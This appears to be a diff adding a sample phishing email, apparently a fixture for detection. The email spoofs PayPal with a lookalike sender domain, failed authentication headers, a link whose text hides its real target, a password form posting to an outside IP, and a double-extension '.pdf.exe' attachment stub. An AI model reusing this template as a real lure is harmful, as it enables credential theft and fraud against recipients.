@@ -1,0 +1,29 @@
+Return-Path: <bounce@mailer-xyz.top>
+Received: from mailer-xyz.top (unknown [185.220.101.4])
+Authentication-Results: mx.example.com; spf=fail smtp.mailfrom=mailer-xyz.top; dkim=none; dmarc=fail header.from=paypa1-security.com
+From: "PayPal Security" <service@paypa1-security.com>
+Reply-To: help-desk@secure-mailbox.xyz
+To: you@example.com
+Subject: URGENT: Your account has been suspended
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="BOUNDARY"
+
+--BOUNDARY
+Content-Type: text/html; charset="utf-8"
+
+<html><body>
+<p>Dear Customer,</p>
+<p>We noticed unusual activity on your account. Your account has been suspended.
+You must verify your account within 24 hours or it will be closed permanently.</p>
+<p>Click here: <a href="http://paypal.com.account-verify.xyz/login">https://www.paypal.com/signin</a></p>
+<p>Or use <a href="https://bit.ly/3xYz12">this secure link</a>.</p>
+<form action="http://185.220.101.4/collect.php"><input type="password" name="pw"></form>
+<p>PayPal Security Team</p>
+</body></html>
+
+--BOUNDARY
+Content-Type: application/octet-stream
+Content-Disposition: attachment; filename="Account_Statement.pdf.exe"
+
+TVqQAAMAAAAEAAAA
+--BOUNDARY--
